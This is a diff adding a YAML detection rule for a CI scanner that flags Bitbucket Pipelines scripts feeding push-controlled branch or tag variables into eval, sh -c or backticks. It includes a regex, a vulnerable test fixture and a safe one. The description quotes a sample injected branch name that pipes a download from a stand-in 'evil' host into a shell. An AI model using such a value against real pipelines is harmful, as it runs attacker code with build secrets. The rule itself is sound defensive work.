@@ -1,0 +1,37 @@
+id: bitbucket-branch-name-injection
+info:
+  name: "Attacker-controlled branch/tag name re-parsed as shell in a Bitbucket script"
+  severity: high
+  cwe: CWE-78
+  description: >
+    `$BITBUCKET_BRANCH`, `$BITBUCKET_TAG` and `$BITBUCKET_PR_DESTINATION_BRANCH` are
+    chosen by whoever pushes. Passing them to `eval`, `sh -c` or backticks makes the shell
+    execute a branch named `x;curl evil|sh` with the build's secrets.
+  remediation: "Never re-evaluate these values; use them only as quoted arguments (\"$BITBUCKET_BRANCH\") and validate them against an allow-list."
+  references:
+    - https://support.atlassian.com/bitbucket-cloud/docs/variables-and-secrets/
+    - https://owasp.org/www-project-top-10-ci-cd-security-risks/CICD-SEC-04-Poisoned-Pipeline-Execution
+  tags: [bitbucket-pipelines, ci, injection]
+target:
+  types: [bitbucket-pipelines]
+matchers:
+  - type: structure
+    query: ['**.script', '**.script.*']
+    value-regex: '(?i)\b(eval|(ba)?sh[ \t]{1,5}-c|bash[ \t]{1,5}-c)\b[^\n]{0,200}\$\{?BITBUCKET_(BRANCH|TAG|PR_DESTINATION_BRANCH)\b|`[^`\n]{0,100}\$\{?BITBUCKET_(BRANCH|TAG|PR_DESTINATION_BRANCH)\b'
+tests:
+  - file: bitbucket-pipelines.yml
+    expect: match
+    content: |
+      pipelines:
+        default:
+          - step:
+              script:
+                - eval "deploy $BITBUCKET_BRANCH"
+  - file: bitbucket-pipelines.yml
+    expect: no-match
+    content: |
+      pipelines:
+        default:
+          - step:
+              script:
+                - ./deploy.sh "$BITBUCKET_BRANCH"
